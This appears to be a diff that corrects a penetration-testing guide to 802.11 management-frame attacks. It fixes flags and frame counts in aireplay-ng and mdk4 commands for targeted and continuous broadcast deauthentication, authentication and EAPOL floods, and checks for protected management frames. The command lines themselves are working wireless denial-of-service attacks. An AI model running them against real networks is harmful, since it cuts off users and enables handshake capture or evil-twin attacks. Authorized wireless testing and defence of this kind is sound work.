@@ -34,13 +34,14 @@ The most-used 802.11 management-frame attack: send a forged deauthentication or 
 Used to force handshake capture, push client to evil twin, or test reconnection behavior.
 
 ```bash
-sudo aireplay-ng --deauth 5 \
-  -a AA:BB:CC:DD:EE:FF \    # AP BSSID
-  -c 11:22:33:44:55:66 \    # client MAC
+# -a AP BSSID, -c client MAC (comments can't follow a trailing backslash)
+sudo aireplay-ng --deauth 2 \
+  -a AA:BB:CC:DD:EE:FF \
+  -c 11:22:33:44:55:66 \
   wlan0mon
 ```
 
-- `--deauth 5` sends 5 deauths (10 frames — 5 to AP, 5 to client). 3–10 is usually enough.
+- With `-c`, each `--deauth` count sends 128 frames (64 to the AP, 64 to the client), so `--deauth 1` or `2` is usually enough.
 - More than 30 in a burst is unnecessarily noisy.
 
 ## Broadcast Deauth (DoS, Use Sparingly)
@@ -51,7 +52,7 @@ sudo aireplay-ng --deauth 0 -a AA:BB:CC:DD:EE:FF wlan0mon
 # --deauth 0 = continuous
 
 # Multiple APs from a list
-sudo mdk4 wlan0mon d -B target_bssids.txt -c 1,6,11
+sudo mdk4 wlan0mon d -b target_bssids.txt -c 1,6,11   # -b = file of BSSIDs; -B = one BSSID
 ```
 
 Only with explicit authorization. Continuous broadcast deauth is a clear DoS signal and trips most WIPS within seconds.
@@ -61,8 +62,9 @@ Only with explicit authorization. Continuous broadcast deauth is a clear DoS sig
 PMF authenticates deauth/disassoc frames. Status visible in beacon RSN capabilities:
 
 ```bash
-sudo airodump-ng wlan0mon -c <ch> --bssid <BSSID>
-# PMF column: Required / Capable / Off
+# airodump-ng has no PMF column. Read the RSN capabilities instead:
+sudo iw dev wlan0 scan | grep -E 'SSID|MFP'         # "MFP-capable" / "MFP-required"
+# or in Wireshark: wlan.rsn.capabilities.mfpr / wlan.rsn.capabilities.mfpc
 ```
 
 | PMF Status | Deauth Effect |
@@ -73,13 +75,19 @@ sudo airodump-ng wlan0mon -c <ch> --bssid <BSSID>
 
 ## Action-Frame Attacks Against PMF
 
-PMF protects deauth/disassoc but doesn't always protect all action frames. Specific action types remain exploitable:
+PMF protects deauth/disassoc and robust action frames. What can still disrupt a PMF client:
+
+- Channel Switch Announcements in unprotected beacons (until Beacon Protection is deployed)
+- EAPOL-Start/Logoff floods against 802.1X networks (`mdk4 e`)
+- SA Query / association-comeback timing abuse, and implementation bugs such as CVE-2019-16275 (hostapd/wpa_supplicant)
+
+For reference, the mdk4 modes that are often mislabelled:
 
 ```bash
-# mdk4 multi-tool attacks
-sudo mdk4 wlan0mon a -a <BSSID>     # auth attack: floods auth frames, AP eventually disconnects clients
-sudo mdk4 wlan0mon m -t <BSSID>     # CTS frame attack — abuse virtual carrier sense
-sudo mdk4 wlan0mon w -t <BSSID>     # WPA-Enterprise: SAE auth flood
+sudo mdk4 wlan0mon a -a <BSSID>     # authentication flood (open-system auth frames)
+sudo mdk4 wlan0mon m -t <BSSID>     # Michael (TKIP) countermeasures exploitation
+sudo mdk4 wlan0mon w -t <BSSID>     # WIDS/WIPS confusion
+sudo mdk4 wlan0mon e -t <BSSID>     # EAPOL-Start / Logoff flood
 ```
 
 Action frames the IEEE 802.11 spec marks as "may be unprotected" include some block-ack and channel-switch announcements — implementation-specific exploitation paths exist but require chipset-specific testing.
